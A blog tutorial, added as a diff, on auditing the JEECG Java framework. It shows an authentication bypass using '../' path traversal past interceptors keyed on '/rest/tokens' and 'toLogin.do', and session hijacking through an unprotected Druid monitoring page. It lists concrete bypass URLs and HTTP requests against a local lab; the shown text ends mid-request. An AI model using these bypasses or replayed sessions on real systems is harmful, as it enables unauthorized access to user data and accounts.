@@ -1,0 +1,751 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>白盒漏洞挖掘 · 月笔记</title>
+<meta name="description" content="0x01 前言 0x02 审计项目配置文件 0x02.1 概述 0x02.2 通读web.xml 0x02.3 通读spring-mvc.xml 0x02.3.1 概述 0x02.3.2 拦截器绕过过程 0x02.3.2.1 概述 0x02.3.2.2 字符集拦截器 0x02.3.2.3 JWT Token校验拦截器 0x02.3.2.4…">
+<meta property="og:title" content="白盒漏洞挖掘 · 月笔记">
+<meta property="og:description" content="0x01 前言 0x02 审计项目配置文件 0x02.1 概述 0x02.2 通读web.xml 0x02.3 通读spring-mvc.xml 0x02.3.1 概述 0x02.3.2 拦截器绕过过程 0x02.3.2.1 概述 0x02.3.2.2 字符集拦截器 0x02.3.2.3 JWT Token校验拦截器 0x02.3.2.4…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/rwwnabg99n13k3zu.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/rwwnabg99n13k3zu.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=代码审计">代码审计</a>
+      <span>/</span><span class="crumb-current">代码审计 / 开源项目审计 / JEECG</span>
+    </nav>
+    <h1>白盒漏洞挖掘</h1>
+    <div class="article-meta">
+      <span>2026-08-27</span><span class="dot">·</span>
+      <span>2.4 万字</span><span class="dot">·</span>
+      <span>约 54 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/rwwnabg99n13k3zu" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<h1 id="0x01-前言">0x01 前言<a class="anchor" href="#0x01-前言" aria-hidden="true">#</a></h1>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">在通过前面几个小章节的学习
+我们已经知道这套源码是SpringMVC+JSP这种模式
+也知道了这套源码的代码结构、路由规则,已经算入门了
+本章节就可以开始进行代码审计的入门学习
+在学习完毕以后,读者们也会发现这种审计思路,是可以比较通用,可复制的</code></pre></figure>
+<h1 id="0x02-审计项目配置文件">0x02 审计项目配置文件<a class="anchor" href="#0x02-审计项目配置文件" aria-hidden="true">#</a></h1>
+<h2 id="0x021-概述">0x02.1 概述<a class="anchor" href="#0x021-概述" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">请记住,在代码审计中,所有的配置文件都是值得一读的,只有理解了所有的配置,才可以挖出别人挖不到的漏洞
+
+如果是未编译前的jeecg源码,它的配置文件一般在如下地址查找:
+文件路径-1: ./jeecg/src/main/webapp/WEB-INF/
+文件路径-2: ./jeecg/src/main/resources/
+
+如果是未编译后的jeecg源码,它的配置文件一般在如下地址查找:
+文件路径-1: ./apache-tomcat-x/webapps/jeecg_war/WEB-INF/
+文件路径-2: ./apache-tomcat-x/webapps/jeecg_war/WEB-INF/classes(resources的内容在这)</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">在企业中一个项目的命名程序员们一般都会遵循一些命名规则,方便入门
+在不同的项目中,可能命名会有一定程度的变化,但是大致命名会遵循如下规则
+
+常⻅的配置文件命名(文件/文件夹都有可能带这些关键字):
+web.xml:
+web项目的配置文件,一般的web工程都会用到web.xml来加载配置
+如: 配置Listener、Filter、Servlet/注册SpringMVC的DispatcherServlet(前端控制器)等...
+
+spring-mvc.xml/DispatcherServlet.xml:
+DispatcherServlet的配置文件,其中包含了Spring MVC框架的核心配置
+如:控制器映射、视图解析器、处理器映射、异常解析器等...
+
+applicationContext.xml:
+应用程序上下文的配置文件,其中包含了Spring框架的核心配置
+如: 数据源、事务管理、AOP、Security、缓存等...
+
+spring-security.xml:
+安全配置文件,其中包含了安全相关的配置
+如: 用户认证、访问控制、角色管理等...
+
+log.xml:
+日志配置文件,其中包含了日志输出的配置信息
+如: 输出格式、输出目的地等...</code></pre></figure>
+<h2 id="0x022-通读webxml">0x02.2 通读web.xml<a class="anchor" href="#0x022-通读webxml" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/webapp/WEB-INF/web.xml
+
+在审计的时候web.xml是必看的
+通过这个web.xml,可以了解这个项目初始化的配置信息
+比如:
+&lt;context-param&gt;...&lt;/context-param&gt;
+&lt;listener&gt;...&lt;/listener&gt;
+&lt;filter&gt;...&lt;/filter&gt;、&lt;filter-mapping&gt;...&lt;/filter-mapping&gt;
+&lt;servlet&gt;...&lt;/servlet&gt;、&lt;servlet-mapping&gt;...&lt;/servlet-mapping&gt;
+welcome页面
+等...
+
+看这个web.xml主要的就是看filter(过滤器)与Servlet
+看filter(过滤器)是为了知道,站点是否有什么全局过滤或是做了权限控制,是否可以进行绕过
+看Servlet是为了知道,站点目前对外的服务有那些,例如:引入了SpringMVC那么就可以直接去审计这些接口</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675171406456-1b459374-ce78-478e-9095-4d7584152101.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675172017939-69c2c35c-eb8f-486b-aed6-a82697919bc2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="0x023-通读spring-mvcxml">0x02.3 通读spring-mvc.xml<a class="anchor" href="#0x023-通读spring-mvcxml" aria-hidden="true">#</a></h2>
+<h3 id="0x0231-概述">0x02.3.1 概述<a class="anchor" href="#0x0231-概述" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/resources/spring-mvc.xml
+
+在审计的时候如果项目引入了SpringMVC那么spring-mvc.xml也是必看的
+spring-mvc.xml是SpringMVC的配置文件
+spring-mvc.xml文件通常用于加载,控制器类controller的配置,视图VIEW的配置,开启注解,注册拦截器
+
+看这个spring-mvc.xml主要的就是看Interceptor(拦截器)
+看Interceptor(拦截器)是为了知道,站点是否有什么全局过滤或是做了权限控制,是否可以进行绕过</code></pre></figure>
+<h3 id="0x0232-拦截器绕过过程">0x02.3.2 拦截器绕过过程<a class="anchor" href="#0x0232-拦截器绕过过程" aria-hidden="true">#</a></h3>
+<h4 id="0x02321-概述">0x02.3.2.1 概述<a class="anchor" href="#0x02321-概述" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">通过下面这张图,可以看得出来该项目的SpringMVC有三个Interceptor(拦截器)
+
+分别是:
+字符集拦截器: ./jeecg/src/main/java/org/jeecgframework/core/interceptors/EncodingInterceptor.java
+JWT Token校验拦截器: ./jeecg/src/main/java/org/jeecgframework/jwt/aop/RestAuthTokenInterceptor.java
+登录权限拦截器: ./jeecg/src/main/java/org/jeecgframework/core/interceptors/AuthInterceptor.java
+
+所以下一步就是读一遍这三个拦截器,查看是否可以绕过登录访问各个接口</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675176146267-d7b401f9-5007-4120-9a77-4379bccc46fc.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h4 id="0x02322-字符集拦截器">0x02.3.2.2 字符集拦截器<a class="anchor" href="#0x02322-字符集拦截器" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">字符集拦截器路径: ./jeecg/src/main/java/org/jeecgframework/core/interceptors/EncodingInterceptor.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675178220101-e1ac284c-f891-4eab-b935-df9dd07ea5bf.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h4 id="0x02323-jwt-token校验拦截器">0x02.3.2.3 JWT Token校验拦截器<a class="anchor" href="#0x02323-jwt-token校验拦截器" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">JWT Token校验拦截器路径: ./jeecg/src/main/java/org/jeecgframework/jwt/aop/RestAuthTokenInterceptor.java
+
+先打开路径: ./jeecg/src/main/resources/spring-mvc.xml
+看一下这个RestAuthTokenInterceptor拦截器的配置
+默认赋值了两个变量,分别是excludeUrls与excludeContainUrls,类型都是List
+excludeUrls变量的类型为List,值默认只有一个“/rest/v2/api-docs”
+excludeContainUrls变量的类型为List,值默认只有一个“/rest/tokens”</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675178601440-eb236d5d-534d-4643-9ce9-a2d4f40c0461.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">看到下图,一共有三个判断条件,满足任意一个判断条件都可以返回“true”,绕过这个拦截器
+所以现在要做的就是尝试绕过这个拦截器
+
+requestPath = 当前请求路径</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675178974049-4181228c-642d-4411-a698-d63a8a8148a8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675179498991-cc5725f6-3faf-480d-8cba-48586dca5808.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">首先是第一个判断:
+requestPath.indexOf(&quot;/rest/&quot;)==-1
+
+只要requestPath变量不出现“/rest/”这个关键字该条件就返回“true”,然后退出该拦截器
+例如:
+“requestPath = /abc/def.do”,会为true,然后退出该拦截器
+“requestPath = /rest/def.do”,会为false,轮到第二个判断进行判断
+这个判断条件,以requestPath变量为主,requestPath变量外部可控,有操作空间,可以记录下来</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">然后是第二个判断:
+excludeUrls.contains(requestPath)
+
+excludeUrls变量的类型为List,值默认只有一个“/rest/v2/api-docs”
+
+List集合中contains()方法,用于判断集合中是否包含指定的元素
+
+固定死路径了,只有requestPath变量等于“/rest/v2/api-docs”才返回“true”,然后退出该拦截器
+没有操作空间,忽略这个判断</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">最后是第三个判断:
+moHuContain(excludeContainUrls, requestPath)
+
+excludeContainUrls变量的类型为List,值默认只有一个“/rest/tokens”
+
+moHuContain()方法代码如下:
+private boolean moHuContain(List&lt;String&gt; list,String key){
+  for(String str : list){
+    if(key.contains(str)){
+        return true;
+    }
+  }
+  return false;
+}
+
+String类中的contains()方法,用于判断指定内容中是否包含括号中的内容
+
+moHuContain()方法会遍历List参数一
+然后将这个String依次调用contains()方法
+简单的说只要requestPath变量里面带有“/rest/tokens”就会为“true”,然后退出该拦截器
+
+例如:
+“requestPath = /rest/tokens/a.do”,会为true,然后退出该拦截器
+“requestPath = /rest/tokens/../../b.do”,会为true,然后退出该拦截器
+“requestPath = /aa/../rest/tokens/../../c.do”,会为true,然后退出该拦截器
+这个判断条件,以requestPath变量为主,requestPath变量外部可控,有操作空间,可以记录下来</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">总结:
+想要绕过这个RestAuthTokenInterceptor拦截器
+方法一(requestPath变量不出现“/rest”这个关键字):
+requestPath = /abc/def.do
+
+方法二(requestPath变量一直带“/rest/tokens”这个关键字):
+requestPath = /rest/tokens/a.do
+requestPath = /rest/tokens/../../b.do
+requestPath = /aa/../rest/tokens/../../c.do
+
+两个方法中选择一个就可以绕过这个拦截器</code></pre></figure>
+<h4 id="0x02324-登录权限拦截器">0x02.3.2.4 登录权限拦截器<a class="anchor" href="#0x02324-登录权限拦截器" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">登录权限拦截器路径: ./jeecg/src/main/java/org/jeecgframework/core/interceptors/AuthInterceptor.java
+
+先打开路径: ./jeecg/src/main/resources/spring-mvc.xml
+看一下这个AuthInterceptor拦截器的配置
+默认赋值了两个变量,分别是excludeUrls与excludeContainUrls,类型都是List
+excludeUrls变量的类型为List,值默认很多,但是不重要,不用理
+excludeContainUrls变量的类型为List,值默认有两个,“toLogin.do”与“rest/”</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675215361983-260a3add-3cc9-443b-a040-9428d595edda.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675184789018-3431a6ab-b879-4241-8c31-7be53a28f80f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675184819618-d8e930e9-baa7-4b6a-941b-f58512f18c69.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">判断条件:
+moHuContain(excludeContainUrls, requestPath)
+
+excludeContainUrls变量的类型为List,值默认有两个,“toLogin.do”与“rest/”
+
+moHuContain()方法代码如下:
+private boolean moHuContain(List&lt;String&gt; list,String key){
+  for(String str : list){
+    if(key.contains(str)){
+        return true;
+    }
+  }
+  return false;
+}
+
+String类中的contains()方法,用于判断指定内容中是否包含括号中的内容
+
+moHuContain()方法会遍历List参数一
+然后将这个String依次调用contains()方法
+简单的说只要requestPath变量里面带有“toLogin.do”或“rest/”就会为“true”,然后退出该拦截器
+
+例如:
+“requestPath = /toLogin.do/a.do”,会为true,然后退出该拦截器
+“requestPath = /toLogin.do/../b.do”,会为true,然后退出该拦截器
+“requestPath = /aa/../toLogin.do/../c.do”,会为true,然后退出该拦截器
+“requestPath = /rest/tokens/a.do”,会为true,然后退出该拦截器
+“requestPath = /rest/tokens/../../b.do”,会为true,然后退出该拦截器
+“requestPath = /aa/../rest/tokens/../../c.do”,会为true,然后退出该拦截器
+这个判断条件,以requestPath变量为主,requestPath变量外部可控,有操作空间,可以记录下来</code></pre></figure>
+<h4 id="0x02325-小结">0x02.3.2.5 小结<a class="anchor" href="#0x02325-小结" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">最终结合RestAuthTokenInterceptor拦截器与AuthInterceptor拦截器
+得出结论可以绕过登录访问各位接口
+只需要requestPath变量带了“/toLogin.do”或是“/rest/tokens”,在配合“../”构造出新路由即可
+
+比如BurpSuite中访问:
+http://127.0.0.1:8088/jeecg_war/toLogin.do/../控制器.do?方法
+http://127.0.0.1:8088/jeecg_war/rest/tokens/../../控制器/方法.do
+这两种方式都可以
+
+也就是说,这个系统所有的接口,现在都可以不用登录,绕过权限判断进行访问</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">如果对于“../”绕过权限验证不理解的可以访问如下文章,进行学习
+路径: Java安全慢游记-&gt;后记章-Java 杂项-&gt;JavaWeb中Tomcat的URL解析差异性学习
+链接: https://www.yuque.com/pmiaowu/gpy1q8/lga5un</code></pre></figure>
+<h3 id="0x0233-拦截器绕过测试">0x02.3.3 拦截器绕过测试<a class="anchor" href="#0x0233-拦截器绕过测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">例如现在要访问后台的用户列表接口
+正常默认访问是会302跳转的,但是构造权限绕过的路由就可以绕过登录正常访问</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">正常默认访问会302跳转:
+http://127.0.0.1:8088/jeecg_war/userController.do?datagrid&amp;field=id,userKey,userName,password</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675186166093-2f5a6c25-f88a-4030-a77f-d4c05274b402.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">构造权限绕过的路由:
+http://127.0.0.1:8088/jeecg_war/rest/tokens/../../userController.do?datagrid&amp;field=id,userKey,userName,password</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675186202492-082ea399-f9af-49b7-b0ca-c63d020c84b8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="0x03-审计项目第三方组件">0x03 审计项目第三方组件<a class="anchor" href="#0x03-审计项目第三方组件" aria-hidden="true">#</a></h1>
+<h2 id="0x031-概述">0x03.1 概述<a class="anchor" href="#0x031-概述" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">开发人员在开发应用程序时可能会引用第三方的组件,这些组件可能被报出过安全漏洞
+但是使用者由于种种原因没有及时升级或是第三方组件配置不当,因此可能导致存在历史遗留的问题</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">第一步是要获取项目引入的全部jar包,如果对这一方面的知识还是不理解的可以访问如下文章,进行学习
+文章路径: Java安全慢游记-&gt;Java 代码审计入门-&gt;Java代码审计-JEECG-&gt;JEECG-路由规则
+文章里面: 解决-jar包内容搜索问题-&gt;获取项目jar包
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/qz6cmo19gvt2ofi4</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">如果还不会搜索第三方组件的漏洞,可以访问如下文章,进行学习
+文章路径: Java安全慢游记-&gt;Java Web常见漏洞-&gt;其它问题-&gt;使用了低版本的组件
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/nhofcr</code></pre></figure>
+<h2 id="0x032-审计策略">0x03.2 审计策略<a class="anchor" href="#0x032-审计策略" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">在代码审计前如果有pom.xml文件,可优先查看pom.xml文件
+没有的话就直接通过jar文件进行,比对分析是否出现了漏洞组件
+分析开发人员所使用的应用程序版本,查看是否具有存在漏洞的版本
+并查看其具体调用位置,看看是否能够组合成相关漏洞</code></pre></figure>
+<h2 id="0x033-druid未授权访问">0x03.3 Druid未授权访问<a class="anchor" href="#0x033-druid未授权访问" aria-hidden="true">#</a></h2>
+<h3 id="0x0331-漏洞挖掘">0x03.3.1 漏洞挖掘<a class="anchor" href="#0x0331-漏洞挖掘" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">打开: ./jeecg/pom.xml
+发现有引入Druid这个第三方组件
+
+注意:
+实战中可以直接去该项目的lib目录,查看是否有引入这个jar包即可
+jar包名称: druid-x.x.x.jar</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679277059418-2953023f-2787-40d6-987b-a8502a67c76f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675307408035-2b914170-0bbc-4f11-b2c2-454c3ccf3492.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">需要明确一点的是Druid本身是不存在漏洞的
+Druid未授权访问是因为开发者配置问题导致的
+所以这里要确定一下该项目的开发者是否有开启Druid监控页面
+如果开启了Druid监控页面,是否有添加用户名密码登录
+如果添加了用户名密码登录,账号密码是不是每套系统都是通用的</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">打开: ./jeecg/src/main/webapp/WEB-INF/web.xml
+固定搜索: com.alibaba.druid.support.http.StatViewServlet
+如果在web.xml中找到了这个类,说明开启了Druid监控页面
+然后在查看这个&lt;servlet&gt;...&lt;/servlet&gt;是否有设置账号密码,如果没有那就可以直接访问</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">如下图看起来是开启了Druid监控页面,并且没有设置账号密码登录
+访问的路由是: /webpage/system/druid/*
+Druid首页: http://127.0.0.1:8088/jeecg_war/webpage/system/druid/index.html
+Druid-Session监控-前端页面: http://127.0.0.1:8088/jeecg_war/webpage/system/druid/websession.html
+
+Druid未授权一般都是直接看“Session监控”这个功能
+这里泄露的主要是用户的session,不管是登陆成功的,没登陆成功的,还是失效的都会储存在这里
+所以可以获取这些session去替换站点的session,查看是否可以登录</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675323287215-90e28b47-f5e0-498e-b750-8de4bfd9133e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675308177448-24c76e79-2c27-4e00-bd50-bc032157d00d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0332-漏洞测试">0x03.3.2 漏洞测试<a class="anchor" href="#0x0332-漏洞测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Druid-Session监控-前端页面:
+http://127.0.0.1:8088/jeecg_war/webpage/system/druid/websession.html
+
+Druid-Session监控-api接口:
+http://127.0.0.1:8088/jeecg_war/webpage/system/druid/websession.json?orderBy=&amp;orderType=asc&amp;page=1&amp;perPageCount=1000000
+
+把该接口泄漏的全部SESSIONID每个都替换一次JEECG的JSESSIONID
+然后访问一个要登录才能访问的接口,如果正常出数据了,说明该JSESSIONID还没过期,还在登录状态</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675309040009-ad21baca-c455-4baf-93fb-56c05bfc4cbd.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">正常默认访问会302跳转:
+GET /jeecg_war/userController.do?datagrid&amp;field=id,userKey,userName,password HTTP/1.1
+Host: 127.0.0.1:8088
+Cache-Control: max-age=0
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Cookie: JSESSIONID=1
+Connection: close</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675309106541-8999cc8d-fb78-4e56-bfe0-db2ee093862b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">替换Druid-Session监控泄漏的SESSIONID正常登录了:
+GET /jeecg_war/userController.do?datagrid&amp;field=id,userKey,userName,password HTTP/1.1
+Host: 127.0.0.1:8088
+Cache-Control: max-age=0
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
